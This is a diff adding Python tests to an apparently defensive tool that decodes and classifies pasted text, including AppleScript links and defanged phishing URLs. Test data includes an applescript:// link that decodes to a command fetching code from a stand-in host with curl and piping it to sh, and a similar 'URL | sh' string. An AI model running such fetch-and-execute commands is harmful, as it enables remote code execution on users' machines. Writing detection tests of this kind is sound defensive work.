@@ -79,3 +79,23 @@ def test_a_text_made_to_be_slow_is_read_at_once(text: str) -> None:
     pasted.guess(text)
     pasted._decode(text)
     assert time.monotonic() - t < 2
+
+
+def test_a_link_that_carries_an_applescript() -> None:
+    f = pasted.to_file(" applescript://com.apple.scripteditor?action=new&script=do%20shell%20script%20%22curl%20https%3A%2F%2Ffacturas.example%2Fa%20%7C%20sh%22 ")
+    assert f["name"] == "pasted.applescript" and f["data"] == b'do shell script "curl https://facturas.example/a | sh"' and f["info"]["decoded"] == "an applescript: link"
+    assert pasted.guess('tell application "Terminal" to do script "id"') == pasted.guess('do shell script "id"') == pasted.guess('set a to "x"\nset b to a\ndo shell script b') == "applescript"
+    assert pasted.guess("set a to b") != "applescript"
+
+
+@pytest.mark.parametrize(("text", "url"), [
+    ("https://facturas.example/verify?id=1", "https://facturas.example/verify?id=1"), ("hxxps://facturas[.]example/a", "https://facturas.example/a"), ("<http://203.0.113.9:8080>", "http://203.0.113.9:8080"),
+])
+def test_a_web_address(text: str, url: str) -> None:
+    f = pasted.to_file(text)
+    assert f["info"]["kind"] == "url" and f["info"]["url"] == url and f["name"] == "pasted.txt" and f["data"] == text.encode()
+
+
+@pytest.mark.parametrize("text", ["see https://facturas.example/a", "https://a.example/ https://b.example/", "ftp://facturas.example/a", "https://a.example/x | sh", "https://"])
+def test_not_only_an_address(text: str) -> None:
+    assert not pasted.address(text) and "url" not in pasted.to_file(text)["info"]
